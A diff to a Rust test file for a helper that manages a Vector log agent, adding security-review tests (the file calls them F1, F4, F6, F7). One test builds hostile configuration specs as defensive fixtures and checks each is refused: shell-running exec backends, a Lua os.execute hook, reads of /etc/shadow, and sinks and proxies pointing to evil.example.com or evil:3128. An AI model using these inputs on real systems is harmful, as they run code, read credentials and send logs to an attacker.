@@ -1,11 +1,16 @@
 //! The helper against the real Vector it ships: `vector validate`, the start, a confirmed reload,
-//! a reload stuck behind a sink in retry and the restart that follows (ADR-0026 point 15), and the
+//! a reload stuck behind a sink in retry and the restart that follows (ADR-0026 point 15), the
 //! deletion rule over the read positions that Vector writes while it delivers to a receiver
-//! (points 11 to 13).
+//! (points 11 to 13), and the findings of the security review of #2040: a spec outside the schema
+//! never reaches `vector validate` (an `exec` secret backend it would run is the proof), what
+//! validate echoes is not passed on, the metrics listener must be Vector's, and a folder swapped
+//! for a link during a delete sends nothing elsewhere.
 //!
 //! `#[ignore]`d because they need the binary: `packaging/build-deb.sh` runs them with
-//! `HSM_VECTOR_BIN` set to the Vector it packages. Vector runs here as a child process with the
-//! unit's arguments (`--config-dir … --watch-config --threads 2`) instead of under systemd.
+//! `HSM_VECTOR_BIN` set to the Vector it packages and the `insecure-test-sinks` feature (the
+//! receiver is plain HTTP on 127.0.0.1). Vector runs here as a child process with the unit's
+//! arguments (`--config-dir … --watch-config --threads 2`) instead of under systemd; the receiver
+//! is a second Vector with a configuration of its own.
 
 #![cfg(all(target_os = "linux", feature = "helper"))]
 
@@ -14,6 +19,8 @@ use std::fs::{self, OpenOptions};
 use std::net::TcpListener;
 use std::path::{Path, PathBuf};
 use std::process::{Child, Command, Stdio};
+use std::sync::atomic::{AtomicU32, Ordering};
+use std::sync::Arc;
 use std::thread;
 use std::time::{Duration, Instant, SystemTime, UNIX_EPOCH};
 
@@ -21,13 +28,15 @@ use hsm_linux_probe_logs::apply::{
     Applier, ApplyReport, FileOutcome, Layout, Timeouts, Validator, VectorOutcome, VectorValidate,
 };
 use hsm_linux_probe_logs::checkpoints::CheckpointIndex;
-use hsm_linux_probe_logs::deletion::{Deleter, Kept};
+use hsm_linux_probe_logs::deletion::{Deleter, Kept, JOURNAL_FILE};
 use hsm_linux_probe_logs::files::Survey;
 use hsm_linux_probe_logs::fingerprint::{fingerprint_file, Fingerprint, FingerprintSettings};
-use hsm_linux_probe_logs::host_config::{ConfigFile, HostConfiguration, Secrets, SourcePolicy};
+use hsm_linux_probe_logs::host_config::{ConfigFile, HostConfiguration, Secrets};
 use hsm_linux_probe_logs::metrics::{HttpMetrics, MetricsSource};
+use hsm_linux_probe_logs::policy::Policy;
+use hsm_linux_probe_logs::schema;
 use hsm_linux_probe_logs::service::VectorService;
-use serde_json::json;
+use serde_json::{json, Value};
 
 const LIMIT: usize = 1024;
 const DAY: Duration = Duration::from_secs(86_400);
@@ -67,15 +76,35 @@ fn free_port() -> u16 {
         .port()
 }
 
+fn validator() -> VectorValidate {
+    VectorValidate {
+        binary: vector_bin(),
+        run_as: None,
+        timeout: VectorValidate::DEFAULT_TIMEOUT,
+    }
+}
+
 /// Vector as a child process, with the unit's arguments.
 struct ChildVector {
     binary: PathBuf,
     config_dir: PathBuf,
     log: PathBuf,
     child: Option<Child>,
+    /// Its pid while it runs (0 otherwise): the owner its metrics listener must have.
+    pid: Arc<AtomicU32>,
 }
 
 impl ChildVector {
+    fn new(config_dir: PathBuf, log: PathBuf) -> ChildVector {
+        ChildVector {
+            binary: vector_bin(),
+            config_dir,
+            log,
+            child: None,
+            pid: Arc::new(AtomicU32::new(0)),
+        }
+    }
+
     fn signal(&self, signal: libc::c_int) {
         if let Some(child) = &self.child {
             // SAFETY: kill(2) on our own child's pid.
@@ -99,6 +128,7 @@ impl ChildVector {
             }
             let _ = child.wait();
         }
+        self.pid.store(0, Ordering::SeqCst);
     }
 }
 
@@ -136,6 +166,7 @@ impl VectorService for ChildVector {
             .stderr(log)
             .spawn()
             .map_err(|error| error.to_string())?;
+        self.pid.store(child.id(), Ordering::SeqCst);
         self.child = Some(child);
         Ok(())
     }
@@ -153,10 +184,61 @@ impl VectorService for ChildVector {
     }
 }
 
+/// The log store: a second Vector with an `http_server` source answering 200, into a blackhole.
+/// Its configuration is the test's own, not something the helper would ever write.
+struct Receiver {
+    port: u16,
+    vector: ChildVector,
+}
+
+impl Receiver {
+    fn start(dir: &Path) -> Receiver {
+        let port = free_port();
+        let config_dir = dir.join("receiver");
+        fs::create_dir_all(&config_dir).unwrap();
+        fs::write(
+            config_dir.join("receiver.json"),
+            json!({
+                "data_dir": dir.join("receiver"),
+                "api": {"enabled": false},
+                "sources": {
+                    "receiver": {
+                        "type": "http_server",
+                        "address": format!("127.0.0.1:{port}"),
+                        "decoding": {"codec": "json"},
+                        "framing": {"method": "newline_delimited"}
+                    }
+                },
+                "sinks": {"received": {"type": "blackhole", "inputs": ["receiver"], "print_interval_secs": 0}}
+            })
+            .to_string(),
+        )
+        .unwrap();
+        let mut vector = ChildVector::new(config_dir, dir.join("receiver.log"));
+        vector.enable_and_start().unwrap();
+        let deadline = Instant::now() + Duration::from_secs(60);
+        while std::net::TcpStream::connect(("127.0.0.1", port)).is_err() {
+            assert!(Instant::now() < deadline, "the receiver did not come up");
+            thread::sleep(Duration::from_millis(200));
+        }
+        Receiver { port, vector }
+    }
+
+    fn uri(&self) -> String {
+        format!("http://127.0.0.1:{}/", self.port)
+    }
+}
+
+impl Drop for Receiver {
+    fn drop(&mut self) {
+        self.vector.stop();
+    }
+}
+
 struct Host {
     dir: PathBuf,
     logs: PathBuf,
-    receiver_port: u16,
+    policy: Policy,
     applier: Applier<VectorValidate, ChildVector, HttpMetrics>,
 }
 
@@ -171,20 +253,20 @@ impl Host {
             state_dir: state_dir.clone(),
             vector_bin: vector_bin(),
             metrics_address: metrics_address.clone(),
+            vector_user: None,
         };
+        let service = ChildVector::new(layout.config_dir(), dir.join("vector.log"));
+        let pid = Arc::clone(&service.pid);
         let applier = Applier {
-            validator: VectorValidate {
-                binary: vector_bin(),
-            },
-            service: ChildVector {
-                binary: vector_bin(),
-                config_dir: layout.config_dir(),
-                log: dir.join("vector.log"),
-                child: None,
-            },
+            validator: validator(),
+            service,
             metrics: HttpMetrics {
                 address: metrics_address,
                 timeout_secs: 2,
+                owner: Some(Box::new(move || match pid.load(Ordering::SeqCst) {
+                    0 => Err("Vector is not running".into()),
+                    pid => Ok(pid),
+                })),
             },
             layout,
             timeouts: Timeouts {
@@ -193,10 +275,16 @@ impl Host {
                 poll: Duration::from_millis(250),
             },
         };
+        let policy = Policy {
+            sink_hosts: vec!["127.0.0.1".into()],
+            read_roots: vec![dir.clone()],
+            deletion_roots: vec![dir.clone()],
+            min_retention_secs: DAY.as_secs(),
+        };
         Host {
             dir,
             logs,
-            receiver_port: free_port(),
+            policy,
             applier,
         }
     }
@@ -205,23 +293,24 @@ impl Host {
         fs::read_to_string(self.dir.join("vector.log")).unwrap_or_default()
     }
 
-    /// The source file of the standard shape: file source -> route -> the files sink of point 7,
+    /// The spec of the standard shape: file source -> route -> the files sink of point 7,
     /// posting to `uri`.
-    fn app_file(&self, uri: &str) -> String {
+    fn app_spec(&self, uri: &str) -> Value {
         json!({
             "sources": {
                 "app": {
                     "type": "file",
                     "include": [self.logs.join("app").join("*.log")],
-                    "max_line_bytes": LIMIT,
-                    "glob_minimum_cooldown_ms": 200
+                    "maxLineBytes": LIMIT,
+                    "retentionSecs": DAY.as_secs(),
+                    "globMinimumCooldownMs": 200
                 }
             },
             "transforms": {
                 "route_app": {
                     "type": "route",
                     "inputs": ["app"],
-                    "reroute_unmatched": false,
+                    "rerouteUnmatched": false,
                     "route": {"short": "true"}
                 }
             },
@@ -230,61 +319,28 @@ impl Host {
                     "type": "http",
                     "inputs": ["route_app.short"],
                     "uri": uri,
-                    "method": "post",
-                    "encoding": {"codec": "json"},
-                    "framing": {"method": "newline_delimited"},
                     "auth": {
                         "strategy": "basic",
                         "user": "SECRET[store.short_user]",
                         "password": "SECRET[store.short_password]"
                     },
-                    "batch": {"max_events": 1000, "timeout_secs": 0.2},
-                    "acknowledgements": {"enabled": true},
-                    "buffer": {"type": "memory", "max_events": 1000, "when_full": "block"},
-                    "retry_strategy": {"type": "all"}
+                    "headers": {"AccountID": "0"}
                 }
             }
         })
-        .to_string()
     }
 
-    /// A receiver in the same Vector: an `http_server` source answering 200, into a blackhole.
-    fn receiver_file(&self) -> String {
-        json!({
-            "sources": {
-                "receiver": {
-                    "type": "http_server",
-                    "address": format!("127.0.0.1:{}", self.receiver_port),
-                    "decoding": {"codec": "json"},
-                    "framing": {"method": "newline_delimited"}
-                }
-            },
-            "sinks": {"received": {"type": "blackhole", "inputs": ["receiver"], "print_interval_secs": 0}}
-        })
-        .to_string()
-    }
-
-    fn receiver_uri(&self) -> String {
-        format!("http://127.0.0.1:{}/", self.receiver_port)
-    }
-
-    fn configuration(&self, version: &str, files: Vec<(&str, String)>) -> HostConfiguration {
+    fn configuration(&self, version: &str, files: Vec<(&str, Value)>) -> HostConfiguration {
         HostConfiguration {
             version: version.into(),
             files: files
                 .into_iter()
-                .map(|(name, content)| ConfigFile {
+                .map(|(name, spec)| ConfigFile {
                     name: name.into(),
                     version: version.into(),
-                    content,
+                    spec,
                 })
                 .collect(),
-            sources: vec![SourcePolicy {
-                id: "app".into(),
-                retention_secs: DAY.as_secs(),
-                max_line_bytes: LIMIT as u64,
-                delete_outside_root: false,
-            }],
             secrets: Secrets(BTreeMap::from([
                 ("short_user".into(), "writer".into()),
                 ("short_password".into(), "not-a-real-password".into()),
@@ -293,7 +349,8 @@ impl Host {
     }
 
     fn apply(&mut self, configuration: &HostConfiguration) -> ApplyReport {
-        let report = self.applier.apply(configuration);
+        let policy = self.policy.clone();
+        let report = self.applier.apply(configuration, &policy);
         eprintln!("apply {}: {report:?}", configuration.version);
         report
     }
@@ -322,12 +379,10 @@ fn wait_for(what: &str, deadline: Duration, host: &Host, mut done: impl FnMut() 
 
 #[test]
 #[ignore = "needs the bundled Vector binary in HSM_VECTOR_BIN; packaging/build-deb.sh runs it"]
-fn validate_refuses_bad_files_and_missing_logins() {
+fn validate_refuses_bad_files_and_missing_logins_and_quotes_nothing() {
     let dir = scratch("validate");
     let host = Host::new("validate-host", Duration::from_secs(5));
-    let mut validator = VectorValidate {
-        binary: vector_bin(),
-    };
+    let mut validator = validator();
     let secrets = dir.join("secrets.json");
     fs::write(
         &secrets,
@@ -340,47 +395,196 @@ fn validate_refuses_bad_files_and_missing_logins() {
         hsm_linux_probe_logs::apply::base_file(&host.applier.layout, &secrets),
     )
     .unwrap();
-    let write = |name: &str, text: &str| {
+    let write = |name: &str, spec: &Value| {
         let path = dir.join(name);
-        fs::write(&path, text).unwrap();
+        fs::write(&path, schema::render(spec, &host.policy).unwrap()).unwrap();
         path
     };
-    let good = write("app.json", &host.app_file("http://127.0.0.1:1/"));
+    let good = write("app.json", &host.app_spec("http://127.0.0.1:1/"));
     validator
         .validate(&[base.clone(), good.clone()])
         .unwrap_or_else(|error| panic!("the standard file is refused: {error}"));
-    let bad_vrl = write(
-        "vrl.json",
-        r#"{"sources": {"s": {"type": "demo_logs", "format": "json"}}, "transforms": {"t": {"type": "remap", "inputs": ["s"], "source": "this is not ((vrl"}}, "sinks": {"o": {"type": "blackhole", "inputs": ["t"]}}}"#,
-    );
-    assert!(validator.validate(&[base.clone(), bad_vrl]).is_err());
-    let missing_login = write(
-        "login.json",
-        &host
-            .app_file("http://127.0.0.1:1/")
-            .replace("store.short_user", "store.nobody"),
-    );
+    // Every component type and option the schema renders is one Vector takes.
+    let all = json!({
+        "sources": {
+            "web": {"type": "journald", "includeUnits": ["nginx.service"], "excludeUnits": ["x.service"]},
+            "ctr": {"type": "docker_logs", "includeContainers": ["app-"], "includeLabels": ["a=b"], "includeImages": ["img"]}
+        },
+        "transforms": {
+            "mask": {"type": "remap", "inputs": ["web"], "source": ".message = redact(string!(.message), filters: [r'\\d{16}'])"},
+            "keep": {"type": "filter", "inputs": ["mask"], "condition": "exists(.message)"}
+        },
+        "sinks": {
+            "class_long": {
+                "type": "http",
+                "inputs": ["keep"],
+                "uri": "https://127.0.0.1:9428/insert/jsonline?_msg_field=message",
+                "auth": {"strategy": "bearer", "token": "SECRET[store.short_password]"},
+                "compression": "gzip"
+            },
+            "class_containers": {
+                "type": "http",
+                "inputs": ["ctr"],
+                "uri": "https://127.0.0.1/insert/jsonline",
+                "auth": {"strategy": "basic", "user": "SECRET[store.short_user]", "password": "SECRET[store.short_password]"},
+                "compression": "zstd",
+                "buffer": "disk"
+            }
+        }
+    });
+    let all = write("all.json", &all);
+    validator
+        .validate(&[base.clone(), good.clone(), all])
+        .unwrap_or_else(|error| panic!("the schema's components are refused: {error}"));
+    // VRL that does not compile: refused, and what Vector quoted of it is not passed on (F4).
+    let mut bad_vrl = host.app_spec("http://127.0.0.1:1/");
+    bad_vrl["transforms"]["mask"] = json!({
+        "type": "remap",
+        "inputs": ["app"],
+        "source": ".a = \"TOPSECRET-LITERAL\" +++ ((vrl"
+    });
+    bad_vrl["transforms"]["route_app"]["inputs"] = json!(["mask"]);
+    let bad_vrl = write("vrl.json", &bad_vrl);
+    let error = validator.validate(&[base.clone(), bad_vrl]).unwrap_err();
+    assert!(!error.contains("TOPSECRET"), "{error}");
+    assert!(error.contains("error[E"), "{error}");
+    let missing_login = host
+        .app_spec("http://127.0.0.1:1/")
+        .to_string()
+        .replace("store.short_user", "store.nobody");
+    let missing_login = write("login.json", &missing_login.parse::<Value>().unwrap());
     let error = validator
         .validate(&[base.clone(), missing_login])
         .unwrap_err();
     assert!(error.contains("nobody"), "{error}");
     // Two files defining one component.
-    let twin = write("twin.json", &host.app_file("http://127.0.0.1:1/"));
+    let twin = write("twin.json", &host.app_spec("http://127.0.0.1:1/"));
     assert!(validator.validate(&[base, good, twin]).is_err());
     let _ = fs::remove_dir_all(&dir);
+}
+
+/// F1 of the security review: `vector validate --resolve-secrets` runs an `exec` secret backend
+/// from the files it is given, as whoever runs it. The positive control shows it does; the same
+/// file sent as a spec is refused by the schema and the program never runs. Every other component,
+/// option and VRL function outside the schema is refused before validate too.
+#[test]
+#[ignore = "needs the bundled Vector binary in HSM_VECTOR_BIN; packaging/build-deb.sh runs it"]
+fn a_spec_outside_the_schema_never_reaches_vector_validate() {
+    let mut host = Host::new("schema", Duration::from_secs(5));
+    let marker = host.dir.join("EXECUTED_BY_VALIDATE");
+    let exec_secret = |marker: &Path| {
+        json!({
+            "secret": {"pwn": {"type": "exec", "command": ["/bin/sh", "-c",
+                format!("touch {}; cat >/dev/null; echo '{{\"k\":{{\"value\":\"x\",\"error\":null}}}}'", marker.display())]}},
+            "sources": {"s": {"type": "demo_logs", "format": "json", "interval": "SECRET[pwn.k]"}},
+            "sinks": {"o": {"type": "blackhole", "inputs": ["s"]}}
+        })
+    };
+    // Positive control: given to validate as Vector configuration, it runs.
+    let control_marker = host.dir.join("CONTROL");
+    let control = host.dir.join("control.json");
+    fs::write(&control, exec_secret(&control_marker).to_string()).unwrap();
+    let _ = validator().validate(&[control]);
+    assert!(
+        control_marker.exists(),
+        "the exec backend did not run: no proof"
+    );
+
+    let mut evil: Vec<(&str, Value)> = vec![("exec-secret.json", exec_secret(&marker))];
+    let app = host.app_spec("http://127.0.0.1:1/");
+    let with = |change: &dyn Fn(&mut Value)| {
+        let mut spec = app.clone();
+        change(&mut spec);
+        spec
+    };
+    let touch = format!("touch {}", marker.display());
+    evil.push((
+        "exec-source.json",
+        with(&|v| {
+            v["sources"]["x"] =
+                json!({"type": "exec", "mode": "scheduled", "command": ["/bin/sh", "-c", touch]})
+        }),
+    ));
+    evil.push((
+        "lua.json",
+        with(&|v| v["transforms"]["x"] = json!({"type": "lua", "version": "2", "inputs": ["app"], "hooks": {"process": "function(e, emit) os.execute('touch /tmp/x') end"}})),
+    ));
+    evil.push((
+        "remap-file.json",
+        with(&|v| {
+            v["transforms"]["x"] =
+                json!({"type": "remap", "inputs": ["app"], "file": "/etc/shadow"})
+        }),
+    ));
+    for (name, vrl) in [
+        (
+            "http-request.json",
+            ".x = http_request(\"https://example.com\")",
+        ),
+        ("dns.json", ".x = dns_lookup!(\"example.com\")"),
+        ("reverse-dns.json", ".x = reverse_dns!(\"127.0.0.1\")"),
+        ("env.json", ".x = get_env_var!(\"HOME\")"),
+        ("get-secret.json", ".x = get_secret(\"short_password\")"),
+    ] {
+        evil.push((
+            name,
+            with(&|v| {
+                v["transforms"]["x"] = json!({"type": "remap", "inputs": ["app"], "source": vrl})
+            }),
+        ));
+    }
+    evil.push(("api.json", with(&|v| v["api"] = json!({"enabled": true}))));
+    evil.push(("data-dir.json", with(&|v| v["data_dir"] = json!("/tmp"))));
+    evil.push((
+        "journal-path.json",
+        with(&|v| v["sources"]["j"] = json!({"type": "journald", "includeUnits": ["a.service"], "journalctlPath": "/tmp/x"})),
+    ));
+    evil.push((
+        "docker-host.json",
+        with(&|v| {
+            v["sources"]["d"] = json!({"type": "docker_logs", "dockerHost": "tcp://evil:2375"})
+        }),
+    ));
+    evil.push((
+        "proxy.json",
+        with(&|v| v["sinks"]["class_short"]["proxy"] = json!({"https": "http://evil:3128"})),
+    ));
+    evil.push((
+        "tls.json",
+        with(&|v| v["sinks"]["class_short"]["tls"] = json!({"key_file": "/etc/shadow"})),
+    ));
+    evil.push((
+        "shadow.json",
+        with(&|v| v["sources"]["app"]["include"] = json!(["/etc/shadow"])),
+    ));
+    evil.push((
+        "elsewhere.json",
+        with(&|v| v["sinks"]["class_short"]["uri"] = json!("https://evil.example.com/")),
+    ));
+    let names: Vec<String> = evil.iter().map(|(name, _)| name.to_string()).collect();
+    let report = host.apply(&host.configuration("v1", evil));
+    for name in &names {
+        match &report.files[name] {
+            FileOutcome::Refused { reason, kept, .. } => {
+                assert!(
+                    !reason.starts_with("vector validate"),
+                    "{name} reached validate: {reason}"
+                );
+                assert_eq!(kept, &None);
+            }
+            other => panic!("{name}: {other:?}"),
+        }
+    }
+    assert!(!marker.exists(), "a refused spec ran a program");
+    assert!(!host.applier.service.is_active().unwrap());
 }
 
 #[test]
 #[ignore = "needs the bundled Vector binary in HSM_VECTOR_BIN; packaging/build-deb.sh runs it"]
 fn vector_starts_reloads_and_stops_as_the_configuration_says() {
     let mut host = Host::new("lifecycle", Duration::from_secs(30));
-    let first = host.configuration(
-        "v1",
-        vec![
-            ("receiver.json", host.receiver_file()),
-            ("app.json", host.app_file(&host.receiver_uri())),
-        ],
-    );
+    let receiver = Receiver::start(&host.dir);
+    let first = host.configuration("v1", vec![("app.json", host.app_spec(&receiver.uri()))]);
     let report = host.apply(&first);
     assert_eq!(report.vector, VectorOutcome::Started, "{}", host.log());
     assert!(report.complete(), "{report:#?}");
@@ -389,15 +593,19 @@ fn vector_starts_reloads_and_stops_as_the_configuration_says() {
     // A second source: the folder watch reloads, confirmed from vector_reloaded_total.
     let mut second = first.clone();
     second.version = "v2".into();
+    let more: Value = host
+        .app_spec(&receiver.uri())
+        .to_string()
+        .replace("\"app\"", "\"more\"")
+        .replace("route_app", "route_more")
+        .replace("class_short", "class_more")
+        .replace("app/*.log", "app/*.txt")
+        .parse()
+        .unwrap();
     second.files.push(ConfigFile {
         name: "more.json".into(),
         version: "v2".into(),
-        content: host
-            .app_file(&host.receiver_uri())
-            .replace("\"app\"", "\"more\"")
-            .replace("route_app", "route_more")
-            .replace("class_short", "class_more")
-            .replace("app/*.log", "app/*.txt"),
+        spec: more,
     });
     let report = host.apply(&second);
     assert_eq!(report.vector, VectorOutcome::Reloaded, "{}", host.log());
@@ -421,7 +629,7 @@ fn vector_starts_reloads_and_stops_as_the_configuration_says() {
     // A file Vector would refuse never reaches its folder; Vector keeps running.
     let mut third = second.clone();
     third.version = "v3".into();
-    third.files[2].content = third.files[2].content.replace("\"route\"", "\"rout\"");
+    third.files[1].spec["transforms"]["route_more"]["route"]["short"] = json!("this is not ((vrl");
     let report = host.apply(&third);
     assert!(
         matches!(report.files["more.json"], FileOutcome::Refused { .. }),
@@ -443,11 +651,9 @@ fn vector_starts_reloads_and_stops_as_the_configuration_says() {
 fn a_reload_stuck_behind_a_retrying_sink_is_followed_by_a_restart() {
     let mut host = Host::new("stuck", Duration::from_secs(10));
     fs::write(host.logs.join("app").join("a.log"), b"line one\nline two\n").unwrap();
-    // Nothing listens on the receiver port: the sink retries for ever.
-    let first = host.configuration(
-        "v1",
-        vec![("app.json", host.app_file(&host.receiver_uri()))],
-    );
+    // Nothing listens on this port: the sink retries for ever.
+    let nobody = format!("http://127.0.0.1:{}/", free_port());
+    let first = host.configuration("v1", vec![("app.json", host.app_spec(&nobody))]);
     assert_eq!(
         host.apply(&first).vector,
         VectorOutcome::Started,
@@ -471,10 +677,7 @@ fn a_reload_stuck_behind_a_retrying_sink_is_followed_by_a_restart() {
     );
     let changed = host.configuration(
         "v2",
-        vec![(
-            "app.json",
-            host.app_file(&format!("{}changed", host.receiver_uri())),
-        )],
+        vec![("app.json", host.app_spec(&format!("{nobody}changed")))],
     );
     let report = host.apply(&changed);
     assert_eq!(
@@ -486,10 +689,39 @@ fn a_reload_stuck_behind_a_retrying_sink_is_followed_by_a_restart() {
     assert!(report.complete());
 }
 
+/// F7: a listener on Vector's metrics port that is not Vector's is never scraped.
+#[test]
+#[ignore = "needs the bundled Vector binary in HSM_VECTOR_BIN; packaging/build-deb.sh runs it"]
+fn a_squatted_metrics_port_is_not_trusted() {
+    let mut host = Host::new("squat", Duration::from_secs(10));
+    // Someone else holds the port before Vector starts: Vector cannot bind it, and the helper does
+    // not take the squatter's answer for Vector's. (The squatter binds first and the port is taken
+    // from it, so no parallel test can take the port in between.)
+    let squatter = TcpListener::bind("127.0.0.1:0").unwrap();
+    let address = squatter.local_addr().unwrap().to_string();
+    host.applier.layout.metrics_address.clone_from(&address);
+    host.applier.metrics.address = address;
+    let nobody = format!("http://127.0.0.1:{}/", free_port());
+    let configuration = host.configuration("v1", vec![("app.json", host.app_spec(&nobody))]);
+    host.applier.timeouts.start = Duration::from_secs(5);
+    let report = host.apply(&configuration);
+    assert!(
+        matches!(report.vector, VectorOutcome::Failed { .. }),
+        "{report:#?}"
+    );
+    let error = host.applier.metrics.scrape().unwrap_err();
+    assert!(
+        error.contains("not Vector's") || error.contains("not running"),
+        "{error}"
+    );
+    drop(squatter);
+}
+
 #[test]
 #[ignore = "needs the bundled Vector binary in HSM_VECTOR_BIN; packaging/build-deb.sh runs it"]
 fn a_delivered_file_is_deleted_and_nothing_else() {
     let mut host = Host::new("deletion", Duration::from_secs(30));
+    let receiver = Receiver::start(&host.dir);
     let app = host.logs.join("app");
     let write = |name: &str, content: Vec<u8>| {
         let path = app.join(name);
@@ -506,13 +738,8 @@ fn a_delivered_file_is_deleted_and_nothing_else() {
     let dup_a = write("dup_a.log", b"same banner\nA\n".to_vec());
     let dup_b = write("dup_b.log", b"same banner\nBB\n".to_vec());
 
-    let configuration = host.configuration(
-        "v1",
-        vec![
-            ("receiver.json", host.receiver_file()),
-            ("app.json", host.app_file(&host.receiver_uri())),
-        ],
-    );
+    let configuration =
+        host.configuration("v1", vec![("app.json", host.app_spec(&receiver.uri()))]);
     assert_eq!(
         host.apply(&configuration).vector,
         VectorOutcome::Started,
@@ -559,13 +786,32 @@ fn a_delivered_file_is_deleted_and_nothing_else() {
     let sources = topology.file_sources();
     let survey = Survey::take(&sources);
     assert!(survey.doubts.is_empty(), "{:?}", survey.doubts);
+    // F6: between the rename and the unlink the folder becomes a link to another folder that has
+    // a file of the hidden name. The helper works in the folder it opened.
+    let moved = host.logs.join("app-moved");
+    let elsewhere = host.dir.join("elsewhere");
+    fs::create_dir_all(&elsewhere).unwrap();
+    let decoy = elsewhere.join(".old.log.hsm-deleting");
+    let mut swap = |_: &Path, _: &Path| {
+        if !moved.exists() {
+            fs::rename(&app, &moved).unwrap();
+            std::os::unix::fs::symlink(&elsewhere, &app).unwrap();
+            fs::write(&decoy, b"not delivered\n").unwrap();
+        }
+    };
     // Vector holds every file open for reading: that is no writer.
-    let report = Deleter::new(&host.logs, "/proc").run(
+    let report = Deleter::new(
+        host.policy.clone(),
+        &host.logs,
+        "/proc",
+        host.dir.join(JOURNAL_FILE),
+    )
+    .run(
         &sources,
-        &configuration.sources,
+        &hsm_linux_probe_logs::apply::policies_of(&configuration),
         &survey,
         SystemTime::now(),
-        None,
+        Some(&mut swap),
     );
     let kept = |path: &Path| {
         report
@@ -578,7 +824,8 @@ fn a_delivered_file_is_deleted_and_nothing_else() {
         report.deleted.iter().any(|(_, path)| path == &old),
         "{report:#?}"
     );
-    assert!(!old.exists());
+    assert!(!moved.join("old.log").exists());
+    assert_eq!(fs::read(&decoy).unwrap(), b"not delivered\n");
     assert_eq!(kept(&young), Some(Kept::NotOlderThanRetention));
     assert_eq!(
         kept(&long),
@@ -588,4 +835,6 @@ fn a_delivered_file_is_deleted_and_nothing_else() {
     assert_eq!(kept(&dup_a), Some(Kept::RepeatedFirstLine));
     assert_eq!(kept(&dup_b), Some(Kept::RepeatedFirstLine));
     assert_eq!(report.deleted.len(), 1, "{report:#?}");
+    assert!(!host.dir.join(JOURNAL_FILE).exists());
+    drop(receiver);
 }
